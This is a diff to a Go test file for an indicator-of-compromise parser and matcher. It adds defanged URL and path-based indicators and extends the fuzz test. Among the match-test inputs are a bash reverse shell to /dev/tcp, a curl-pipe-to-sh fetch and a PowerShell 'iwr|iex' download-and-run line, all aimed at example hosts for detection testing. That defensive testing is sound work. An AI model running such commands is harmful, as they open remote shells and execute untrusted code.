@@ -2,6 +2,7 @@ package enrich
 
 import (
 	"fmt"
+	"net/netip"
 	"slices"
 	"strings"
 	"testing"
@@ -15,11 +16,11 @@ func TestParseFeeds(t *testing.T) {
 	items, skipped := Parse("\uFEFF# Feed\n; comment\n// comment\n" +
 		"198.51.100.7\n198.51.100.7 # again\n203.0.113.0/24\n::ffff:198.51.100.8\n2001:db8::1\n" +
 		"\"2026-01-02 10:00:00\",\"198.51.100.9\",\"443\"\n" +
-		"0.0.0.0 ads.example.com\nhxxps://user@Bad[.]Example.org:8443/x?y\n*.wild.example.net.\n" +
+		"0.0.0.0 ads.example.com\nhxxps://user@Bad[.]Example.org:8443\nhxxps://user@Files[.]Example.org:8443/X?y\nhttp://198.51.100.11/m\n*.wild.example.net.\n" +
 		"D41D8CD98F00B204E9800998ECF8427E\n198.51.100.10:4444\n" +
 		"10.0.0.0/8\n192.168.1.1\n127.0.0.1\n0.0.0.0/0\nfirst_seen,ip\nnot an indicator\ncom\n")
 	want := []string{"198.51.100.7", "203.0.113.0/24", "198.51.100.8", "2001:db8::1", "198.51.100.9", "ads.example.com",
-		"bad.example.org", "wild.example.net", "d41d8cd98f00b204e9800998ecf8427e", "198.51.100.10"}
+		"bad.example.org", "files.example.org/X?y", "198.51.100.11", "wild.example.net", "d41d8cd98f00b204e9800998ecf8427e", "198.51.100.10"}
 	if !slices.Equal(items, want) {
 		t.Errorf("got  %q\nwant %q", items, want)
 	}
@@ -29,15 +30,18 @@ func TestParseFeeds(t *testing.T) {
 }
 
 func TestMatch(t *testing.T) {
-	l := NewLists(map[string][]string{"nets": {"203.0.113.0/24", "2001:db8:1::/48"}, "names": {"bad.example", "d41d8cd98f00b204e9800998ecf8427e", "198.51.100.7"}})
+	l := NewLists(map[string][]string{"nets": {"203.0.113.0/24", "2001:db8:1::/48"}, "names": {"bad.example", "files.example/a/Evil.ps1", "files.example/uc?id=5", "d41d8cd98f00b204e9800998ecf8427e", "198.51.100.7"}})
 	for text, want := range map[string]string{
-		"from 203.0.113.9 port 5":                      "203.0.113.9",
-		"::ffff:203.0.113.9":                           "203.0.113.9",
-		"bash -i >& /dev/tcp/198.51.100.7/4444":        "198.51.100.7",
-		"connect 198.51.100.7:443, ok":                 "198.51.100.7",
-		"src=2001:db8:1::5:":                           "2001:db8:1::5",
-		"[2001:db8:1::5]:443":                          "2001:db8:1::5",
-		"curl -s http://CDN.Bad.Example:80/x.sh|sh":    "bad.example",
+		"from 203.0.113.9 port 5":                        "203.0.113.9",
+		"::ffff:203.0.113.9":                             "203.0.113.9",
+		"bash -i >& /dev/tcp/198.51.100.7/4444":          "198.51.100.7",
+		"connect 198.51.100.7:443, ok":                   "198.51.100.7",
+		"src=2001:db8:1::5:":                             "2001:db8:1::5",
+		"[2001:db8:1::5]:443":                            "2001:db8:1::5",
+		"curl -s http://CDN.Bad.Example:80/x.sh|sh":      "bad.example",
+		"iwr https://u@Files.example:443/a/Evil.ps1|iex": "files.example/a/Evil.ps1",
+		"see 'http://files.example/uc?id=5'.":            "files.example/uc?id=5",
+		"http://files.example/ http://files.example/uc?id=6 files.example/a/evil.ps1": "",
 		"mail to a@bad.example.":                       "bad.example",
 		"MD5=D41D8CD98F00B204E9800998ECF8427E,SHA1=00": "d41d8cd98f00b204e9800998ecf8427e",
 		"notbad.example bad.example.org":               "",
@@ -124,6 +128,9 @@ func FuzzLists(f *testing.F) {
 		l := NewLists(map[string][]string{"x": items})
 		for _, it := range items {
 			word, _, _ := strings.Cut(it, "/")
+			if _, err := netip.ParsePrefix(it); err != nil && word != it {
+				word = "http://" + it
+			}
 			if _, _, ok := l.Match(&event.Event{Message: "to " + word + " now"}); !ok {
 				t.Fatalf("%q is listed but not found", it)
 			}
